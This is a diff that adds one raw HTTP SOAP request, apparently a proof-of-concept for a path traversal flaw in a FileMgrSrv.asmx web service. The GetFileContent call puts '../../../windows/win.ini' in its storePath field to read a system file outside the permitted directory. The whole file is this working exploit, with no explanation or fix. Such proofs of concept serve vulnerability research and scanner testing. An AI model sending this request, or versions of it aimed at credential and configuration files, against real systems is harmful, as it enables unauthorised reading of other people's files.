@@ -1,0 +1,14 @@
+POST /cwbase/service/cepp/FileMgrSrv.asmx HTTP/1.1
+Host: 
+SOAPAction: "http://tempuri.org/GetFileContent"
+Content-Type: text/xml; charset=utf-8
+
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body>
+    <GetFileContent xmlns="http://tempuri.org/">
+      <storePath>../../../windows/win.ini</storePath>
+      <offSet>1</offSet>
+    </GetFileContent>
+  </soap:Body>
+</soap:Envelope>
